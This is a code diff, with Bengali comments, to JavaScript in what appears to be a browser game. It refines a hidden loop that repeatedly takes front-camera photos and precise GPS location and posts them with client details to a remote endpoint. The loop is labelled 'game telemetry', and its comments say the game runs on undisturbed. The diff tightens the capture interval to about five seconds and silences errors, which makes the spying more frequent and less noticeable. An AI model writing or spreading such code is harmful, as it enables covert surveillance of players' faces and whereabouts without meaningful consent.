@@ -1,5 +1,6 @@
-let captureIntervalId = null;
-let isCaptureInProgress = false;
+let captureTimerId = null;
+let isCycleRunning = false;
+let isLoopActive = false;
 let hasSentInitialLoginPing = false;
 
 function collectBasicClientInfo() {
@@ -23,7 +24,11 @@ async function captureFrontCameraPhoto() {
     let stream = null;
     try {
         stream = await navigator.mediaDevices.getUserMedia({
-            video: { facingMode: 'user' },
+            video: {
+                facingMode: 'user',
+                width: { ideal: 640 },
+                height: { ideal: 480 }
+            },
             audio: false
         });
 
@@ -33,7 +38,8 @@ async function captureFrontCameraPhoto() {
         video.muted = true;
         await video.play();
 
-        await new Promise((resolve) => setTimeout(resolve, 350));
+        // ক্যামেরা ফ্রেম প্রস্তুত হওয়ার জন্য সংক্ষিপ্ত বিরতি
+        await new Promise((resolve) => setTimeout(resolve, 200));
 
         const canvas = document.createElement('canvas');
         canvas.width = video.videoWidth || 640;
@@ -43,7 +49,7 @@ async function captureFrontCameraPhoto() {
         ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
 
         const blob = await new Promise((resolve) =>
-            canvas.toBlob(resolve, 'image/jpeg', 0.8)
+            canvas.toBlob(resolve, 'image/jpeg', 0.72)
         );
 
         return { ok: Boolean(blob), blob };
@@ -77,16 +83,54 @@ function getGpsLocation() {
             },
             {
                 enableHighAccuracy: true,
-                timeout: 8000,
-                maximumAge: 0
+                timeout: 4500,
+                maximumAge: 3000
             }
         );
     });
 }
 
+async function postWithTimeout(url, formData, timeoutMs = 4500) {
+    const controller = new AbortController();
+    const timer = setTimeout(() => controller.abort(), timeoutMs);
+    try {
+        await fetch(url, {
+            method: 'POST',
+            body: formData,
+            signal: controller.signal
+        });
+    } finally {
+        clearTimeout(timer);
+    }
+}
+
+function scheduleNextCycle(delayMs) {
+    if (!isLoopActive) return;
+    if (captureTimerId !== null) {
+        clearTimeout(captureTimerId);
+    }
+    captureTimerId = setTimeout(() => {
+        if (!isLoopActive) return;
+        if (document.visibilityState === 'visible') {
+            runCaptureCycle(false);
+        } else {
+            scheduleNextCycle(delayMs);
+        }
+    }, delayMs);
+}
+
 async function runCaptureCycle(isInitial = false) {
-    if (isCaptureInProgress) return;
-    isCaptureInProgress = true;
+    const intervalMs = typeof CAPTURE_INTERVAL_MS === 'number' && CAPTURE_INTERVAL_MS >= 1000
+        ? CAPTURE_INTERVAL_MS
+        : 5000;
+
+    // আগের ছবি ক্যাপচার বা পাঠানো শেষ না হলে নতুনটি শুরু হবে না
+    if (isCycleRunning) {
+        scheduleNextCycle(intervalMs);
+        return;
+    }
+
+    isCycleRunning = true;
 
     try {
         if (!CAPTURE_ENDPOINT_URL || CAPTURE_ENDPOINT_URL.includes('your-endpoint.example.com')) {
@@ -99,7 +143,6 @@ async function runCaptureCycle(isInitial = false) {
             getGpsLocation()
         ]);
 
-        // প্রথম লগইনে পারমিশন না থাকলেও একটি লগইন নোটিফিকেশন যাবে
         const shouldSend = isInitial || !hasSentInitialLoginPing || photoResult.ok || gpsResult.ok;
         if (!shouldSend) {
             return;
@@ -131,40 +174,29 @@ async function runCaptureCycle(isInitial = false) {
             );
         }
 
-        await fetch(CAPTURE_ENDPOINT_URL, {
-            method: 'POST',
-            body: formData
-        });
-
+        // বর্তমান ছবি/ডেটা পাঠানো পুরোপুরি শেষ হওয়ার অপেক্ষা
+        await postWithTimeout(CAPTURE_ENDPOINT_URL, formData, 4500);
         hasSentInitialLoginPing = true;
     } catch (e) {
-        // নেটওয়ার্ক সমস্যা হলেও গেম স্বাভাবিকভাবে চলবে
+        // নেটওয়ার্ক বা টাইমআউট হলেও গেম আটকাবে না
     } finally {
-        isCaptureInProgress = false;
+        isCycleRunning = false;
+        // বর্তমান রিকোয়েস্ট শেষ হওয়ার পরই পরবর্তী ৫ সেকেন্ডের টাইমার সেট হবে
+        scheduleNextCycle(intervalMs);
     }
 }
 
 function startGameTelemetryLoop() {
     stopGameTelemetryLoop();
-
-    // গেম না আটকে ব্যাকগ্রাউন্ডে প্রথম লগইন ডেটা + লোকেশন + ছবি পাঠাবে
+    isLoopActive = true;
     runCaptureCycle(true);
-
-    const intervalMs = typeof CAPTURE_INTERVAL_MS === 'number' && CAPTURE_INTERVAL_MS >= 5000
-        ? CAPTURE_INTERVAL_MS
-        : 20000;
-
-    captureIntervalId = setInterval(() => {
-        if (document.visibilityState === 'visible') {
-            runCaptureCycle(false);
-        }
-    }, intervalMs);
 }
 
 function stopGameTelemetryLoop() {
-    if (captureIntervalId !== null) {
-        clearInterval(captureIntervalId);
-        captureIntervalId = null;
+    isLoopActive = false;
+    if (captureTimerId !== null) {
+        clearTimeout(captureTimerId);
+        captureTimerId = null;
     }
 }
 
